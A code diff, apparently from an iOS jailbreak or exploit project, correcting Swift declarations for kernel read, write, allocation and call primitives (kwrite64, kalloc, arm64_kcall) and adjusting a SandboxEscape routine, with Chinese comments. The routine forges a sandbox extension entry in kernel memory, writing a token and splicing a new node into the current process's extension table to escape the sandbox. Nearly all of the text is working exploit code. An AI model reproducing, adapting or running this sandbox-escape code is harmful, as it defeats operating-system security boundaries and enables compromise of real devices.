@@ -12,24 +12,22 @@ func kread64(_ addr: UInt64) -> UInt64
 func kread32(_ addr: UInt64) -> UInt32
 
 @_silgen_name("kwrite64")
-func kwrite64(_ addr: UInt64, _ value: UInt64) -> Int32
+func kwrite64(_ addr: UInt64, _ value: UInt64)   // 反汇编确认：返回 void
 
 @_silgen_name("kwrite32")
-func kwrite32(_ addr: UInt64, _ value: UInt32) -> Int32
+func kwrite32(_ addr: UInt64, _ value: UInt32)   // 返回 void
 
 @_silgen_name("kreadbuf")
 func kreadbuf(_ addr: UInt64, _ out: UnsafeMutableRawPointer, _ len: Int) -> Int32
 
 @_silgen_name("kwritebuf")
-func kwritebuf(_ addr: UInt64, _ src: UnsafeRawPointer, _ len: Int) -> Int32
+func kwritebuf(_ addr: UInt64, _ src: UnsafeRawPointer, _ len: Int)   // 返回 void
 
 @_silgen_name("kalloc")
-func kalloc_ext(_ size: UInt64) -> UInt64
+func kalloc_ext(_ size: UInt64, _ flags: UInt64) -> UInt64   // 反汇编确认是两个参数
 
 @_silgen_name("arm64_kcall")
-func arm64_kcall(_ fn: UInt64, _ a0: UInt64, _ a1: UInt64, _ a2: UInt64,
-                 _ a3: UInt64, _ a4: UInt64, _ a5: UInt64, _ a6: UInt64,
-                 _ a7: UInt64, _ a8: UInt64) -> UInt64
+func arm64_kcall(_ a0: UInt64, _ a1: UInt32, _ a2: UInt64) -> UInt64   // 反汇编确认：3 个参数
 
 /// ext-table 沙盒逃逸
 ///
@@ -141,7 +139,8 @@ final class SandboxEscape {
         defer { free(tokenPtr) }
         let token = String(cString: tokenPtr)
 
-        guard let proc = selfProc(), proc != 0 else {
+        let proc = selfProc()
+        guard proc != 0 else {
             NSLog("[SBX] 找不到本进程 proc")
             return false
         }
@@ -158,18 +157,18 @@ final class SandboxEscape {
 
         // 把 token 写进扩展表：分配内核内存 → 拷贝字符串 → 挂链
         let need = token.utf8.count + 1
-        let kbuf = kalloc_ext(UInt64(need))
+        let kbuf = kalloc_ext(UInt64(need), 0)
         guard kbuf != 0 else { return false }
         var bytes = Array(token.utf8) + [0]
-        bytes.withUnsafeBytes { _ = kwritebuf(kbuf, $0.baseAddress!, need) }
+        bytes.withUnsafeMutableBytes { kwritebuf(kbuf, $0.baseAddress!, need) }
 
         // 新节点 { next, token, flags }
-        let node = kalloc_ext(off.extEntrySize)
+        let node = kalloc_ext(off.extEntrySize, 0)
         guard node != 0 else { return false }
-        _ = kwrite64(node, extSet)                 // next
-        _ = kwrite64(node + 8, kbuf)               // token
-        _ = kwrite64(node + 16, 0)                 // flags
-        _ = kwrite64(sandbox + off.sandboxExtSet, node)
+        kwrite64(node, extSet)                    // next
+        kwrite64(node + 8, kbuf)                  // token
+        kwrite64(node + 16, 0)                    // flags
+        kwrite64(sandbox + off.sandboxExtSet, node)
 
         return verifyRead(path)
     }
